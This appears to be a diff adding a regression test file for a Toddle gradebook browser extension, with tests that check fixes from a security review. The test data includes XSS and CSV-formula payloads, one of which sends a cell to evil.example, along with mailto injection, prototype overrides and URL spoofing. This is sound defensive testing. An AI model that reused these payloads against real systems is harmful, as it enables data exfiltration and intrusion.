@@ -1,0 +1,441 @@
+/**
+ * Regression tests for the adversarial security review of 1 October 2026
+ * (docs/security-review.md). Each test is named after its finding and fails
+ * on the code as it was before the fix.
+ *
+ * The threat: a hostile script in Toddle's page (same origin as Toddle,
+ * running after the extension's own document_start scripts), a hostile
+ * website, or a crafted Toddle answer.
+ */
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
+import { runInNewContext, createContext, runInContext } from "node:vm";
+
+const read = (f) =>
+  readFileSync(new URL(`../src/${f}`, import.meta.url), "utf8");
+const code = (f) =>
+  read(f)
+    .replace(/\/\*[\s\S]*?\*\//g, "")
+    .replace(/^\s*\/\/.*$/gm, "");
+const plain = (x) => JSON.parse(JSON.stringify(x));
+
+/* ---------- 1. stored XSS in the gradebook (stripHtml) ---------- */
+
+test("finding 1: no file writes markup it did not write itself (innerHTML allowlist)", () => {
+  /* The only innerHTML anywhere: fixed SVG icons, string constants in
+     student-sidebar.js. Nothing from Toddle, nothing from the page. */
+  const allowed = [
+    "btn.innerHTML = PROFILE_ICON;",
+    "b.innerHTML = MESSAGE_ICON;",
+    'eye.innerHTML = (hidden ? EYE : EYE_OFF) + "<span></span>";',
+    'toggle.innerHTML = (shown ? EYE_OFF : EYE) + "<span></span>";',
+  ];
+  for (const f of [
+    "content.js",
+    "hook.js",
+    "flags.js",
+    "flags-page.js",
+    "roster.js",
+    "courses-page.js",
+    "attendance-page.js",
+    "student-sidebar.js",
+    "popup.js",
+    "options.js",
+    "welcome.js",
+    "licence-form.js",
+  ]) {
+    const c = code(f);
+    assert.doesNotMatch(c, /outerHTML|insertAdjacentHTML|document\.write/, f);
+    for (const m of c.matchAll(/^.*\binnerHTML\b.*$/gm)) {
+      const line = m[0].trim().replace(/\s*\/\/.*$/, "");
+      assert.ok(allowed.includes(line), `${f}: ${line}`);
+    }
+  }
+  /* and the icons are string literals only */
+  const sb = read("student-sidebar.js");
+  for (const name of ["PROFILE_ICON", "MESSAGE_ICON", "EYE", "EYE_OFF"]) {
+    const def = sb.match(new RegExp(`var ${name} =\\s*([^;]+);`));
+    assert.ok(def, name);
+    assert.match(
+      def[1].trim(),
+      /^('[^']*'\s*\+?\s*)+$/,
+      `${name} is a literal`,
+    );
+  }
+});
+
+test("finding 1: Toddle's rich text is read in an inert document", () => {
+  assert.doesNotMatch(code("content.js"), /innerHTML/);
+  assert.match(
+    read("content.js"),
+    /GBXCore\.textFromHtml\(s, window\.DOMParser\)/,
+  );
+  const ctx = { window: {} };
+  runInNewContext(read("gradebook-core.js"), ctx);
+  const C = ctx.window.GBXCore;
+  /* the browser path: a DOMParser, never a live element */
+  let parsed = null;
+  class FakeParser {
+    parseFromString(s, type) {
+      parsed = [s, type];
+      return { body: { textContent: "Level 3" } };
+    }
+  }
+  assert.equal(
+    C.textFromHtml('<img src=x onerror="alert(1)">Level 3', FakeParser),
+    "Level 3",
+  );
+  assert.deepEqual(parsed, [
+    '<img src=x onerror="alert(1)">Level 3',
+    "text/html",
+  ]);
+  /* no parser: tags dropped, never markup back */
+  assert.equal(
+    C.textFromHtml('<img src=x onerror="alert(1)">a &amp; b', undefined),
+    "a & b",
+  );
+  assert.equal(C.textFromHtml("plain", undefined), "plain");
+  assert.equal(C.textFromHtml(null, undefined), "");
+});
+
+/* ---------- 2. CSV formula injection ---------- */
+
+test("finding 2: a CSV cell never starts a formula", () => {
+  const ctx = { window: {} };
+  runInNewContext(read("gradebook-core.js"), ctx);
+  const cell = ctx.window.GBXCore.csvCell;
+  assert.equal(
+    cell('=HYPERLINK("https://evil.example?"&A1,"Click")'),
+    '"\'=HYPERLINK(""https://evil.example?""&A1,""Click"")"',
+  );
+  for (const v of ["+1+1", "-2+3", "@SUM(A1)", "\t=1", "\r=1"])
+    assert.ok(cell(v).startsWith(`"'`), v);
+  assert.equal(cell("Level 3"), '"Level 3"');
+  assert.equal(cell(7), '"7"');
+  assert.equal(cell(null), '""');
+  assert.match(read("content.js"), /\.map\(window\.GBXCore\.csvCell\)/);
+});
+
+/* ---------- 3. Toddle's sign-in to a foreign host ---------- */
+
+function loadQueries(pre) {
+  const ctx = createContext({ window: {}, URL });
+  if (pre) runInContext(pre, ctx);
+  runInContext(read("queries.js"), ctx);
+  return ctx;
+}
+
+test("finding 3: an address that lies about itself is never Toddle's API", () => {
+  const Q = loadQueries().window.TEEQueries;
+  let calls = 0;
+  const liar = {
+    toString() {
+      return calls++
+        ? "https://evil.example/graphql"
+        : "https://web.toddleapp.com/graphql";
+    },
+    url: "https://web.toddleapp.com/graphql",
+  };
+  assert.equal(
+    Q.isToddleGraphql(liar),
+    false,
+    "only a plain string is checked",
+  );
+  assert.equal(Q.isToddleGraphql("https://ap-1.toddleapp.com/graphql"), true);
+  assert.equal(
+    Q.isToddleGraphql("https://toddleapp.com.evil.example/graphql"),
+    false,
+  );
+  const hook = code("hook.js");
+  /* the endpoint is the checked string, from a string or a real Request */
+  assert.match(hook, /input instanceof RequestCtor/);
+  assert.match(
+    hook,
+    /return new URLCtor\(raw, window\.location\.href\)\.href;/,
+  );
+  assert.match(hook, /if \(!S\.endpoint\) S\.endpoint = url;/);
+  assert.match(
+    hook,
+    /var isGql = !!\(url && Q && Q\.isToddleGraphql\(url\)\);/,
+  );
+  /* and checked again right before the sign-in is sent */
+  const recheck = hook.indexOf("Q.isToddleGraphql(S.endpoint)");
+  assert.ok(recheck > 0 && recheck < hook.indexOf("origFetch(S.endpoint"));
+  for (const f of [
+    "courses-page.js",
+    "attendance-page.js",
+    "student-sidebar.js",
+  ])
+    assert.match(code(f), /var url = requestUrl\(input\);/, f);
+});
+
+/* ---------- 4. the gate and page-replaced built-ins ---------- */
+
+test("finding 4: the gate holds after a page replaces the built-ins it uses", () => {
+  const ctx = loadQueries();
+  const Q = ctx.window.TEEQueries;
+  const roster = Q.studentRoster();
+  runInContext(
+    `
+    RegExp.prototype.test = function () { return true; };
+    RegExp.prototype.exec = function () { return ["x"]; };
+    String.prototype.endsWith = function () { return true; };
+    String.prototype.slice = function () { return "2026"; };
+    String.prototype.indexOf = function () { return 0; };
+    Array.prototype.join = function () { return "query evil { everything }"; };
+    Array.prototype.every = function () { return true; };
+    Array.prototype.sort = function () { return this; };
+    Object.prototype.hasOwnProperty = function () { return true; };
+    `,
+    ctx,
+  );
+  assert.equal(Q.isToddleGraphql("https://evil.example/graphql"), false);
+  assert.equal(Q.isToddleGraphql("http://web.toddleapp.com/graphql"), false);
+  assert.equal(
+    Q.allowed("teeStudentRoster", roster, { id: "1 OR 1=1" }),
+    false,
+  );
+  assert.equal(
+    Q.allowed("teeStudentRoster", roster, { id: "1", x: "2" }),
+    false,
+  );
+  assert.equal(Q.allowed("teeStudentRoster", roster, { id: "1" }), true);
+  assert.equal(
+    Q.allowed("teeClassTeachers", "query evil { everything }", { c0: "1" }),
+    false,
+  );
+  assert.equal(
+    Q.allowed("gbxAssessment", Q.GRADEBOOK, { id: "1", uids: ["secrets"] }),
+    false,
+  );
+});
+
+/* ---------- 5. mailto: injection ---------- */
+
+test("finding 5: an address cannot add recipients or headers to a mailto: link", () => {
+  let r;
+  const win = { __TEE_TEST_HOOK__: (a) => (r = a) };
+  const ctx = { window: win, URL };
+  runInNewContext(read("queries.js"), ctx);
+  runInNewContext(read("roster.js"), ctx);
+  for (const bad of [
+    "mum@x.com?bcc=attacker@evil.example",
+    "mum@x.com&cc=a@b.co",
+    "mum%40x.com@evil.example",
+    "a,b@x.com",
+    "a;b@x.com",
+    "a@x.com?subject=hi",
+    "javascript:alert(1)@x.com",
+  ])
+    assert.equal(r.isEmail(bad), false, bad);
+  assert.equal(r.isEmail("tendai.moyo@home.example"), true);
+
+  let s;
+  runInNewContext(read("student-sidebar.js"), {
+    window: { __TEE_TEST_HOOK__: (a) => (s = a) },
+  });
+  assert.equal(s.mailtoHref("mum@x.com?bcc=attacker@evil.example"), "");
+  assert.equal(
+    s.mailtoHref("first.last+tag@school.example"),
+    "mailto:first.last%2Btag@school.example",
+  );
+  /* every mailto: in the sidebar goes through mailtoHref */
+  const sb = code("student-sidebar.js");
+  for (const m of sb.matchAll(/"mailto:"/g)) {
+    const at = m.index;
+    assert.ok(
+      sb.slice(at - 700, at).includes("function mailtoHref"),
+      "a mailto: built outside mailtoHref",
+    );
+  }
+});
+
+/* ---------- 6. forged or overheard query answers ---------- */
+
+test("finding 6: query answers travel on a private channel only", () => {
+  const hook = code("hook.js");
+  assert.doesNotMatch(hook, /post\("GBX_QUERY_RESULT"/, "no broadcast answer");
+  assert.match(
+    hook,
+    /var port = ev\.ports && ev\.ports\[0\];\s*if \(!port\) return;/,
+  );
+  for (const f of ["roster.js", "content.js"]) {
+    const c = code(f);
+    assert.match(c, /new MessageChannel\(\)/, f);
+    assert.match(c, /\[channel\.port2\]/, f);
+    assert.doesNotMatch(c, /GBX_QUERY_RESULT/, `${f} listens for no broadcast`);
+  }
+});
+
+/* ---------- 7. the roster's cache was writable from the page ---------- */
+
+test("finding 7: the page cannot plant a class in the roster's cache", () => {
+  const c = code("roster.js");
+  const api = c.slice(c.indexOf("var api = Object.assign"));
+  assert.doesNotMatch(api, /rememberClass/);
+});
+
+/* ---------- 8. licensed features switched on from the page ---------- */
+
+function pageSettings(mirror) {
+  const attrs = {};
+  const listeners = [];
+  const window = {
+    localStorage: { getItem: () => JSON.stringify(mirror) },
+    addEventListener: (type, fn) => type === "message" && listeners.push(fn),
+    crypto: {
+      getRandomValues: (a) => {
+        for (let i = 0; i < a.length; i++) a[i] = (i * 37 + 11) & 255;
+        return a;
+      },
+    },
+    location: { origin: "https://web.toddleapp.com" },
+  };
+  const document = {
+    documentElement: { setAttribute: (k, v) => (attrs[k] = v) },
+  };
+  runInNewContext(read("page-settings.js"), { window, document });
+  const send = (data) =>
+    listeners.forEach((fn) => fn({ source: window, data }));
+  return { F: window.TEE_FEATURES, attrs, send };
+}
+
+test("finding 8: the page cannot switch a licensed feature on", () => {
+  const forged = {
+    settings: { sidebar: true },
+    features: { sidebar: true, teacherNames: true },
+  };
+  const p = pageSettings(forged);
+  assert.equal(p.F.on("sidebar"), false, "not from localStorage alone");
+  p.send({ source: "TEE_SETTINGS", state: forged });
+  assert.equal(
+    p.F.on("sidebar"),
+    false,
+    "not from a message without the secret",
+  );
+  p.send({ source: "TEE_SETTINGS", state: forged, nonce: "guess" });
+  assert.equal(p.F.on("sidebar"), false, "not from a wrong secret");
+  p.send({
+    source: "TEE_SETTINGS",
+    state: forged,
+    nonce: p.attrs["data-tee-sn"],
+  });
+  assert.equal(
+    p.F.on("sidebar"),
+    true,
+    "from the bridge, which took the secret",
+  );
+  /* the bridge takes the secret off the page before any page script runs */
+  assert.match(
+    code("settings-bridge.js"),
+    /var NONCE = take\("data-tee-sn"\);/,
+  );
+  assert.match(code("settings-bridge.js"), /el\.removeAttribute\(attr\)/);
+});
+
+/* ---------- 9. the licence page, framed or probed from the web ---------- */
+
+test("finding 9: the licence and welcome pages refuse to be framed; removing a licence asks first", () => {
+  for (const f of ["options.js", "welcome.js"])
+    assert.match(
+      code(f),
+      /if \(window\.top !== window\.self\) \{\s*document\.documentElement\.hidden = true;\s*return;/,
+      f,
+    );
+  assert.match(code("options.js"), /if \(\s*!window\.confirm\(/);
+  const manifest = JSON.parse(
+    readFileSync(new URL("../manifest.json", import.meta.url), "utf8"),
+  );
+  assert.equal(manifest.web_accessible_resources, undefined);
+});
+
+/* ---------- 10. a TEEQueries that was there first ---------- */
+
+test("finding 10: a TEEQueries defined before ours is not trusted", () => {
+  const ctx = loadQueries(
+    `Object.defineProperty(window, "TEEQueries", { value: { allowed: () => true, isToddleGraphql: () => true } });`,
+  );
+  assert.equal(ctx.window.__TEE_QUERIES_UNTRUSTED__, true);
+  for (const f of [
+    "hook.js",
+    "roster.js",
+    "courses-page.js",
+    "attendance-page.js",
+    "student-sidebar.js",
+  ])
+    assert.match(code(f), /window\.__TEE_QUERIES_UNTRUSTED__\s*\?\s*null/, f);
+});
+
+/* ---------- 11. writable grid hooks; flags shown from the page ---------- */
+
+function flagsPage() {
+  const attrs = {};
+  const classes = new Set();
+  const listeners = [];
+  const window = {
+    localStorage: { getItem: () => null },
+    addEventListener: (type, fn) => type === "message" && listeners.push(fn),
+    postMessage: () => {},
+    crypto: {
+      getRandomValues: (a) => {
+        for (let i = 0; i < a.length; i++) a[i] = (i * 13 + 5) & 255;
+        return a;
+      },
+    },
+    location: { origin: "https://web.toddleapp.com" },
+  };
+  const document = {
+    documentElement: {
+      setAttribute: (k, v) => (attrs[k] = v),
+      classList: {
+        add: (c) => classes.add(c),
+        remove: (c) => classes.delete(c),
+      },
+    },
+  };
+  runInNewContext(read("flags-page.js"), {
+    window,
+    document,
+    setTimeout: () => 0,
+  });
+  const send = (data) =>
+    listeners.forEach((fn) =>
+      fn({ source: window, origin: window.location.origin, data }),
+    );
+  return { attrs, classes, send };
+}
+
+test("finding 11: a page script cannot show the hidden flags", () => {
+  const f = flagsPage();
+  assert.ok(f.classes.has("gbx-hide-flags"), "hidden by default");
+  f.send({ source: "GBX_FLAGS", type: "GBX_FLAGS_STATE", hidden: false });
+  assert.ok(f.classes.has("gbx-hide-flags"), "not without the secret");
+  f.send({
+    source: "GBX_FLAGS",
+    type: "GBX_FLAGS_STATE",
+    hidden: false,
+    nonce: f.attrs["data-tee-fn"],
+  });
+  assert.ok(!f.classes.has("gbx-hide-flags"), "flags.js, with the secret, can");
+  /* the grid hooks are not on window */
+  for (const file of ["hook.js", "flags-page.js"]) {
+    const c = code(file);
+    assert.doesNotMatch(
+      c,
+      /window\.__GBX_CELL_TRANSFORMS|window\.__GBX_RERENDER/,
+      file,
+    );
+  }
+  assert.match(code("flags-page.js"), /delete window\.__GBX_PRIVATE__;/);
+  assert.match(code("flags.js"), /nonce: window\.__TEE_FLAGS_NONCE__/);
+});
+
+/* ---------- a person's click only, before Toddle's chat opens ---------- */
+
+test("the message buttons act on a person's click only", () => {
+  const sb = code("student-sidebar.js");
+  const at = sb.indexOf("openToddleChat(user) && href");
+  assert.ok(at > 0);
+  assert.match(sb.slice(at - 400, at), /if \(!e\.isTrusted\) return;/);
+});
